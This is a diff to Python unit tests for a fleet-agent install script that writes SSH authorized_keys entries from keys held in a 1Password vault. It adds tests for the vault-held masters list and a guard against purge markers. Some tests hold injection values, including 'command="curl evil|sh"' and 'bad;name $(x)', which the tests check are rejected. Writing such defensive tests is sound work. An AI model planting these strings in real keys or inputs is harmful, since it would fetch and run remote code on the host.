@@ -1100,6 +1100,7 @@ class InstallScript(unittest.TestCase):
                            '  if [ "$a" = /usr/local/libexec/fleet-agent ]; then\n'
                            '    [ "${AGENT_PRESENT:-0}" = 1 ] && echo "root:root 755"; exit 0\n'
                            '  fi\ndone\nexec command -p stat "$@"\n')
+        (self.root / "op-masters").write_text("alpha beta\n")
         self.env = dict(os.environ, PATH=f"{self.bin}:{os.environ['PATH']}", HOME=str(self.home),
                         STUB_DIR=str(self.root))
 
@@ -1128,12 +1129,12 @@ class InstallScript(unittest.TestCase):
         self.assertIn("enable-linger", log)
 
     def test_keys_written_with_forced_command_and_idempotent(self):
-        (self.root / "op-public-key-REDACTED-HOST").write_text(self.KEY_A + "\n")
-        (self.root / "op-public-key-REDACTED-HOST").write_text(self.KEY_B + "\n")
+        (self.root / "op-public-key-alpha").write_text(self.KEY_A + "\n")
+        (self.root / "op-public-key-beta").write_text(self.KEY_B + "\n")
         self.run_script()
         lines = self.ak().splitlines()
         self.assertEqual(len(lines), 2)
-        for line, master in zip(lines, ("REDACTED-HOST", "REDACTED-HOST")):
+        for line, master in zip(lines, ("alpha", "beta")):
             self.assertTrue(line.startswith('restrict,command="/usr/local/libexec/fleet-agent" ssh-ed25519 '), line)
             self.assertTrue(line.endswith(f" fleet-master-{master}"), line)
         self.assertNotIn("masterA@host", self.ak(), "original comment is replaced")
@@ -1151,12 +1152,12 @@ class InstallScript(unittest.TestCase):
             "ssh-ed25519 AAAAUSER user@laptop\n"
             'restrict,command="/usr/local/libexec/fleet-agent" ssh-ed25519 AAAAOLD fleet-master-retired\n'
         )
-        (self.root / "op-public-key-REDACTED-HOST").write_text(self.KEY_A + "\n")
+        (self.root / "op-public-key-alpha").write_text(self.KEY_A + "\n")
         self.run_script()
         text = self.ak()
         self.assertIn("ssh-ed25519 AAAAUSER user@laptop", text)
         self.assertNotIn("fleet-master-retired", text)
-        self.assertIn("fleet-master-REDACTED-HOST", text)
+        self.assertIn("fleet-master-alpha", text)
 
     def test_authorized_keys_symlink_is_preserved_and_target_updated_atomically(self):
         ssh = self.home / ".ssh"
@@ -1167,14 +1168,14 @@ class InstallScript(unittest.TestCase):
         target.write_text("ssh-ed25519 AAAAUSER user@laptop\n")
         (ssh / "authorized_keys").symlink_to(target)
         inode_before = target.stat().st_ino
-        (self.root / "op-public-key-REDACTED-HOST").write_text(self.KEY_A + "\n")
+        (self.root / "op-public-key-alpha").write_text(self.KEY_A + "\n")
         proc = self.run_script()
         self.assertEqual(proc.returncode, 0, proc.stderr)
         self.assertTrue((ssh / "authorized_keys").is_symlink(), "the symlink must not be replaced by a file")
         self.assertEqual((ssh / "authorized_keys").resolve(), target.resolve())
         text = target.read_text()
         self.assertIn("ssh-ed25519 AAAAUSER user@laptop", text)
-        self.assertIn("fleet-master-REDACTED-HOST", text)
+        self.assertIn("fleet-master-alpha", text)
         self.assertEqual(oct(target.stat().st_mode & 0o777), "0o600")
         self.assertNotEqual(target.stat().st_ino, inode_before, "written through a temp file + rename, not truncated in place")
         leftovers = [p.name for p in list(store.iterdir()) + list(ssh.iterdir()) if p.name.startswith(".authorized_keys")]
@@ -1186,9 +1187,9 @@ class InstallScript(unittest.TestCase):
         ak = ssh / "authorized_keys"
         ak.write_text("ssh-ed25519 AAAAUSER user@laptop\n")
         inode_before = ak.stat().st_ino
-        (self.root / "op-public-key-REDACTED-HOST").write_text(self.KEY_A + "\n")
+        (self.root / "op-public-key-alpha").write_text(self.KEY_A + "\n")
         self.run_script()
-        self.assertIn("fleet-master-REDACTED-HOST", self.ak())
+        self.assertIn("fleet-master-alpha", self.ak())
         self.assertNotEqual(ak.stat().st_ino, inode_before)
 
     def test_script_is_run_after_so_deferrals_are_retried(self):
@@ -1203,25 +1204,34 @@ class InstallScript(unittest.TestCase):
         ssh.mkdir(exist_ok=True)
         (ssh / "authorized_keys").write_text("".join(
             'restrict,command="/usr/local/libexec/fleet-agent" ssh-ed25519 AAAAK%s fleet-master-%s\n' % (m, m)
-            for m in ("REDACTED-HOST", "REDACTED-HOST")))
+            for m in ("alpha", "beta")))
 
-    def test_fast_path_agent_and_keys_present_runs_nothing_privileged_and_is_silent(self):
+    def test_in_sync_host_is_silent_and_rewrites_nothing(self):
         self._ready_keys()
+        for m, k in (("alpha", self.KEY_A), ("beta", self.KEY_B)):
+            (self.root / f"op-public-key-{m}").write_text(k + "\n")
+        ak = self.home / ".ssh/authorized_keys"
+        ak.write_text("".join(
+            'restrict,command="/usr/local/libexec/fleet-agent" %s fleet-master-%s\n' % (" ".join(k.split()[:2]), m)
+            for m, k in (("alpha", self.KEY_A), ("beta", self.KEY_B))))
+        self._stub("loginctl", 'echo yes\n')
+        before, mtime = self.ak(), ak.stat().st_mtime_ns
         self.env["AGENT_PRESENT"] = "1"
         proc = self.run_script()
         self.assertEqual((proc.returncode, proc.stdout, proc.stderr), (0, "", ""))
-        self.assertFalse((self.root / "sudo.log").exists(), "no sudo on the fast path")
-        self.assertFalse((self.root / "secret-read.log").exists(), "no secret read on the fast path")
+        self.assertEqual(self.ak(), before)
+        self.assertEqual(ak.stat().st_mtime_ns, mtime)
 
-    def test_fast_path_not_taken_when_a_master_line_is_missing(self):
+    def test_a_missing_master_line_is_added_without_reinstalling_the_agent(self):
         self._ready_keys()
         ak = self.home / ".ssh/authorized_keys"
-        ak.write_text("".join(ln + "\n" for ln in ak.read_text().splitlines() if "REDACTED-HOST" not in ln))
+        ak.write_text("".join(ln + "\n" for ln in ak.read_text().splitlines() if "beta" not in ln))
         self.env["AGENT_PRESENT"] = "1"
-        (self.root / "op-public-key-REDACTED-HOST").write_text(self.KEY_B + "\n")
+        (self.root / "op-public-key-alpha").write_text(self.KEY_A + "\n")
+        (self.root / "op-public-key-beta").write_text(self.KEY_B + "\n")
         proc = self.run_script()
         self.assertEqual(proc.returncode, 0, proc.stderr)
-        self.assertIn("fleet-master-REDACTED-HOST", self.ak())
+        self.assertIn("fleet-master-beta", self.ak())
         log = self.root / "sudo.log"
         self.assertNotIn("install", log.read_text() if log.exists() else "", "agent already installed")
 
@@ -1238,12 +1248,13 @@ class InstallScript(unittest.TestCase):
         self.assertEqual(self.ak(), "")
 
     def test_keys_are_read_through_secret_read_from_the_infra_vault_never_op(self):
-        (self.root / "op-public-key-REDACTED-HOST").write_text(self.KEY_A + "\n")
-        (self.root / "op-public-key-REDACTED-HOST").write_text(self.KEY_B + "\n")
+        (self.root / "op-public-key-alpha").write_text(self.KEY_A + "\n")
+        (self.root / "op-public-key-beta").write_text(self.KEY_B + "\n")
         self.run_script()
         reads = (self.root / "secret-read.log").read_text().split("\n")
-        self.assertIn("op://Infra/Fleet/public-key-REDACTED-HOST", reads)
-        self.assertIn("op://Infra/Fleet/public-key-REDACTED-HOST", reads)
+        self.assertIn("op://Infra/Fleet/masters", reads)
+        self.assertIn("op://Infra/Fleet/public-key-alpha", reads)
+        self.assertIn("op://Infra/Fleet/public-key-beta", reads)
         self.assertFalse((self.root / "op.log").exists(), "the op CLI must not be called")
         self.assertNotIn("op read", self.rendered)
         self.assertNotIn("op://" + "Private", self.rendered)
@@ -1268,18 +1279,120 @@ class InstallScript(unittest.TestCase):
     def test_unreadable_key_keeps_the_existing_line(self):
         ssh = self.home / ".ssh"
         ssh.mkdir()
-        old = 'restrict,command="/usr/local/libexec/fleet-agent" ssh-ed25519 AAAAKEEP fleet-master-REDACTED-HOST'
+        old = 'restrict,command="/usr/local/libexec/fleet-agent" ssh-ed25519 AAAAKEEP fleet-master-beta'
         (ssh / "authorized_keys").write_text(old + "\n")
-        (self.root / "op-public-key-REDACTED-HOST").write_text(self.KEY_A + "\n")
+        (self.root / "op-public-key-alpha").write_text(self.KEY_A + "\n")
         proc = self.run_script()
         self.assertIn(old, self.ak())
-        self.assertIn("REDACTED-HOST", proc.stderr)
+        self.assertIn("beta", proc.stderr)
 
     def test_option_injection_through_1password_value_is_rejected(self):
-        (self.root / "op-public-key-REDACTED-HOST").write_text('command="curl evil|sh" ssh-ed25519 AAAAx\n')
-        (self.root / "op-public-key-REDACTED-HOST").write_text('ssh-rsa AAAAB3NzaC1yc2E x\n')
+        (self.root / "op-public-key-alpha").write_text('command="curl evil|sh" ssh-ed25519 AAAAx\n')
+        (self.root / "op-public-key-beta").write_text('ssh-rsa AAAAB3NzaC1yc2E x\n')
         self.run_script()
         self.assertEqual(self.ak(), "")
+
+    # ---- masters list comes from the vault, never from the repo --------------
+
+    LINE = 'restrict,command="/usr/local/libexec/fleet-agent" ssh-ed25519 %s fleet-master-%s\n'
+
+    def _seed(self, *pairs):
+        ssh = self.home / ".ssh"
+        ssh.mkdir(exist_ok=True)
+        text = "ssh-ed25519 AAAAUSER user@laptop\n" + "".join(self.LINE % (b, m) for m, b in pairs)
+        (ssh / "authorized_keys").write_text(text)
+        return text
+
+    def test_masters_unreadable_leaves_authorized_keys_byte_identical(self):
+        (self.root / "op-masters").unlink()
+        seeded = self._seed(("alpha", "AAAAOLDA"), ("beta", "AAAAOLDB"))
+        (self.root / "op-public-key-alpha").write_text(self.KEY_A + "\n")
+        mtime = (self.home / ".ssh/authorized_keys").stat().st_mtime_ns
+        proc = self.run_script()
+        self.assertEqual(proc.returncode, 0, proc.stderr)
+        self.assertEqual(self.ak(), seeded)
+        self.assertEqual((self.home / ".ssh/authorized_keys").stat().st_mtime_ns, mtime)
+        self.assertIn("masters list unreadable, authorized_keys unchanged", proc.stderr)
+        self.assertEqual(len(proc.stderr.strip().splitlines()), 1, proc.stderr)
+
+    def test_masters_empty_or_invalid_only_is_treated_as_unreadable(self):
+        for value in ("", "   \n", "bad;name $(x) 'q'", "REDACTED-HOST"):
+            with self.subTest(value=value):
+                (self.root / "op-masters").write_text(value)
+                seeded = self._seed(("alpha", "AAAAOLDA"))
+                (self.root / "op-public-key-alpha").write_text(self.KEY_A + "\n")
+                proc = self.run_script()
+                self.assertEqual(proc.returncode, 0, proc.stderr)
+                self.assertEqual(self.ak(), seeded)
+
+    def test_masters_readable_but_no_key_readable_never_revokes_or_rewrites(self):
+        seeded = self._seed(("alpha", "AAAAOLDA"), ("gamma", "AAAAOLDG"))
+        mtime = (self.home / ".ssh/authorized_keys").stat().st_mtime_ns
+        proc = self.run_script()   # op-masters = "alpha beta", no key file at all
+        self.assertEqual(proc.returncode, 0, proc.stderr)
+        self.assertEqual(self.ak(), seeded, "gamma is retired but nothing may be revoked when no key was read")
+        self.assertEqual((self.home / ".ssh/authorized_keys").stat().st_mtime_ns, mtime)
+        self.assertNotIn("removed key", proc.stdout)
+
+    def test_masters_comma_separated_and_deduplicated(self):
+        (self.root / "op-masters").write_text("alpha,beta, alpha\n")
+        (self.root / "op-public-key-alpha").write_text(self.KEY_A + "\n")
+        (self.root / "op-public-key-beta").write_text(self.KEY_B + "\n")
+        self.run_script()
+        self.assertEqual(len(self.ak().splitlines()), 2)
+
+    def test_masters_list_is_capped_at_eight(self):
+        names = ["m%d" % i for i in range(10)]
+        (self.root / "op-masters").write_text(" ".join(names))
+        for n in names:
+            (self.root / f"op-public-key-{n}").write_text(self.KEY_A + "\n")
+        self.run_script()
+        self.assertEqual(len(self.ak().splitlines()), 8)
+
+    def test_retired_master_removed_only_when_the_list_is_valid(self):
+        (self.root / "op-public-key-alpha").write_text(self.KEY_A + "\n")
+        (self.root / "op-public-key-beta").write_text(self.KEY_B + "\n")
+        self._seed(("retired", "AAAAOLD"))
+        proc = self.run_script()
+        self.assertEqual(proc.returncode, 0, proc.stderr)
+        self.assertNotIn("fleet-master-retired", self.ak())
+        self.assertIn("ssh-ed25519 AAAAUSER user@laptop", self.ak())
+        # A dropped invalid token makes the list untrustworthy for revocation.
+        (self.root / "op-masters").write_text("alpha beta bad;name")
+        seeded = self._seed(("retired", "AAAAOLD"))
+        self.run_script()
+        self.assertIn("fleet-master-retired", self.ak())
+        self.assertIn("fleet-master-alpha", self.ak())
+        self.assertIn(seeded.splitlines()[0], self.ak())
+
+    def test_unreadable_other_key_does_not_revoke_when_one_key_was_read(self):
+        (self.root / "op-masters").write_text("alpha beta")
+        (self.root / "op-public-key-alpha").write_text(self.KEY_A + "\n")
+        seeded = self._seed(("beta", "AAAAKEEP"))
+        self.run_script()
+        self.assertIn(self.LINE % ("AAAAKEEP", "beta"), self.ak())
+        self.assertIn("fleet-master-alpha", self.ak())
+        self.assertIn(seeded.splitlines()[0], self.ak())
+
+
+class InstallScriptNoHardcodedMasters(unittest.TestCase):
+    """Regression guard: a history purge once replaced the master names with a marker."""
+
+    MARKER = "REDACTED" + "-HOST"
+
+    def test_install_script_has_no_purge_marker(self):
+        self.assertNotIn(self.MARKER, INSTALL_TMPL.read_text())
+
+    def test_install_script_reads_masters_from_the_vault(self):
+        text = INSTALL_TMPL.read_text()
+        self.assertIn("${OP_ITEM}/masters", text)
+        self.assertNotRegex(text, r'(?m)^MASTERS="[^"]+"')
+
+    def test_no_purge_marker_in_the_fleet_agent_install_path(self):
+        # Scoped guard: other known sites are tracked as follow-ups in the PR.
+        for rel in (".chezmoiscripts/03-configure/run_after_install-fleet-agent.sh.tmpl",
+                    "dot_local/share/fleet/agent/fleet-agent.sh"):
+            self.assertNotIn(self.MARKER, (ROOT / rel).read_text(), rel)
 
 
 def sysup_function(name):
@@ -1497,17 +1610,6 @@ class InstallScriptStatic(unittest.TestCase):
     def test_file_is_run_after(self):
         # run_after_: every apply, after the targets (secret-read config written).
         self.assertTrue(INSTALL_TMPL.name.startswith("run_after_"))
-
-    def test_fast_path_precedes_any_sudo_or_secret_read(self):
-        fast = self.code.index("if agent_ok && keys_ok; then")
-        for needle in ("sudo ", "python3 \"$SECRET_READ\"", "read_key ", "loginctl"):
-            first = self.code.index(needle)
-            # definitions (agent_ok/keys_ok/read_key) may precede; invocations may not.
-            if needle == "read_key ":
-                first = self.code.index('$(read_key')
-            self.assertGreater(first, fast, needle)
-        self.assertNotIn("sudo", self.code[:fast])
-        self.assertIn("exit 0", self.code[fast:fast + 80])
 
     def test_every_exit_is_exit_0(self):
         exits = re.findall(r"\bexit\b(?:\s+(\S+))?", self.code.replace("exit !found", ""))
